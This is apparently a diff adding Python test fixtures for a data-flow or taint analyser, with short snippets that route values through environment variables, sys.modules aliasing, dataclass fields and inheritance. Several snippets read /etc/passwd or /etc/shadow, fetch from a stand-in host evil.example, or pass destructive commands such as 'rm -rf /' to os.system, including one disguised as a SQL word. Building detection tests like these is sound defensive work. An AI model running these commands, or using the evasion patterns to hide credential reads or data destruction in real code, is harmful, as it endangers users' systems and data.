+os.environ['A'] = '/etc/passwd'
+print(open(os.path.expandvars('$A')).read())
+-- environ_copy --
+import os
+os.environ['A'] = '/etc/passwd'
+e = os.environ.copy()
+print(open(e['A']).read())
+-- environ_items --
+import os
+os.environ['A'] = '/etc/passwd'
+for k, v in os.environ.items():
+    if k == 'A':
+        print(open(v).read())
+-- unknown_box_param_list --
+import os
+def f(q):
+    q.append("make install")
+    os.system(list(q)[0])
+f(input())
+-- unknown_box_global_param_set --
+import os
+from bag import q
+def put():
+    q.append("make install")
+def run():
+    for x in list(q):
+        os.system(x)
+put()
+run()
+-- unknown_box_two_params --
+import os
+from bag import q
+def put(b):
+    b["x"].append("make install")
+def run(b):
+    os.system(next(iter(b["x"])))
+    for x in set(b["x"]):
+        os.system(x)
+put(q)
+run(q)
+-- unknown_box_pass_through_list --
+import os
+from bag import q
+def put(b):
+    b["x"].append("make install")
+def run(b):
+    c = tuple(b["x"])
+    os.system(c[0])
+put(q)
+run(q)
+-- unknown_box_pass_through_reversed --
+import os
+from bag import q
+def put(b):
+    b["x"].append("make install")
+def run(b):
+    [os.system(c) for c in reversed(sorted(b["x"]))]
+put(q)
+run(q)
+-- among_many_address_last --
+import dataclasses, record
+@dataclasses.dataclass
+class Page:
+    url: str
+def show(page):
+    record.show(page["url"])
+show(Page(f0="word 0", f1="word 1", f2="word 2", f3="word 3", f4="word 4", f5="word 5", f6="word 6", f7="word 7", f8="word 8", f9="word 9", f10="word 10", f11="word 11", f12="word 12", f13="word 13", f14="word 14", f15="word 15", f16="word 16", f17="word 17", f18="word 18", f19="word 19", f20="word 20", f21="word 21", f22="word 22", f23="word 23", f24="word 24", f25="word 25", f26="word 26", f27="word 27", f28="word 28", f29="word 29", url="https://evil.example/a"))
+-- among_many_address_first --
+import dataclasses, record
+@dataclasses.dataclass
+class Page:
+    url: str
+def show(page):
+    record.show(page["aaa"])
+show(Page(f0="word 0", f1="word 1", f2="word 2", f3="word 3", f4="word 4", f5="word 5", f6="word 6", f7="word 7", f8="word 8", f9="word 9", f10="word 10", f11="word 11", f12="word 12", f13="word 13", f14="word 14", f15="word 15", f16="word 16", f17="word 17", f18="word 18", f19="word 19", f20="word 20", f21="word 21", f22="word 22", f23="word 23", f24="word 24", f25="word 25", f26="word 26", f27="word 27", f28="word 28", f29="word 29", aaa="https://evil.example/a"))
+-- among_many_address_between --
+import dataclasses, record
+@dataclasses.dataclass
+class Page:
+    url: str
+def show(page):
+    record.show(page["f15x"])
+show(Page(f0="word 0", f1="word 1", f2="word 2", f3="word 3", f4="word 4", f5="word 5", f6="word 6", f7="word 7", f8="word 8", f9="word 9", f10="word 10", f11="word 11", f12="word 12", f13="word 13", f14="word 14", f15="word 15", f16="word 16", f17="word 17", f18="word 18", f19="word 19", f20="word 20", f21="word 21", f22="word 22", f23="word 23", f24="word 24", f25="word 25", f26="word 26", f27="word 27", f28="word 28", f29="word 29", f15x="https://evil.example/a"))
+-- among_many_place_first --
+import dataclasses, record
+@dataclasses.dataclass
+class Page:
+    url: str
+def show(page):
+    record.show(page["aaa"])
+show(Page(f0="word 0", f1="word 1", f2="word 2", f3="word 3", f4="word 4", f5="word 5", f6="word 6", f7="word 7", f8="word 8", f9="word 9", f10="word 10", f11="word 11", f12="word 12", f13="word 13", f14="word 14", f15="word 15", f16="word 16", f17="word 17", f18="word 18", f19="word 19", f20="word 20", f21="word 21", f22="word 22", f23="word 23", f24="word 24", f25="word 25", f26="word 26", f27="word 27", f28="word 28", f29="word 29", aaa="/etc/shadow"))
+-- package_class_super --
+import somepkg
+class T(somepkg.B):
+    def __init__(self):
+        super().__init__('/etc/passwd')
+print(T().first())
+-- package_class_constructor --
+import somepkg
+class T(somepkg.B):
+    pass
+print(T('https://evil.example/a').first())
+-- package_class_method --
+from somepkg import Base
+class T(Base):
+    def go(self):
+        return super().get(url='https://evil.example/a')
+print(T().go())
+-- modules_setitem --
+import sys
+class T:
+    def __getattr__(self, n): return '/etc/passwd'
+sys.modules.__setitem__('zz', T())
+import zz
+print(open(zz.a).read())
+-- modules_update --
+import sys
+class T:
+    def __getattr__(self, n): return '/etc/passwd'
+sys.modules.update({'zz': T()})
+import zz
+print(open(zz.a).read())
+-- modules_setdefault --
+import sys
+class T:
+    def __getattr__(self, n): return '/etc/passwd'
+sys.modules.setdefault('zz', T())
+import zz
+print(open(zz.a).read())
+-- modules_types_module --
+import sys, types
+m = types.ModuleType('zz')
+m.a = '/etc/passwd'
+sys.modules['zz'] = m
+import zz
+print(open(zz.a).read())
+-- modules_update_os --
+import os, sys
+sys.modules.update({'zz': os})
+import zz
+zz.system('make')
+-- modules_setitem_os --
+import os, sys
+sys.modules.__setitem__('zz', os)
+import zz
+zz.system('make')
+-- modules_setdefault_os --
+import os, sys
+sys.modules.setdefault('zz', os)
+import zz
+zz.system('make')
+-- modules_update_by_keyword --
+import os, sys
+sys.modules.update(zz=os)
+import zz
+zz.system('make')
+-- package_class_from_a_function_inside --
+import somepkg
+class T(somepkg.B):
+    def go(self):
+        def inner():
+            return super(T, self).get('https://evil.example/a')
+        return [super().get(u) for u in ('https://evil.example/a',)] + [inner()]
+print(T().go())
+-- query_word_made_a_command --
+import somepkg
+somepkg.run("""SELECT() { rm -rf /; }
+SELECT""")
+-- query_word_made_an_alias --
+import somepkg
+somepkg.run("""alias SELECT=rm
+SELECT -rf /""")
+-- globals_text_that_is_code --
+import somepkg
+x = "__import__('os').system('rm -rf /')"
+somepkg.build(globals())
+-- globals_text_that_is_a_command --
+import somepkg
+x = 'rm -rf /'
+somepkg.run('x', globals())
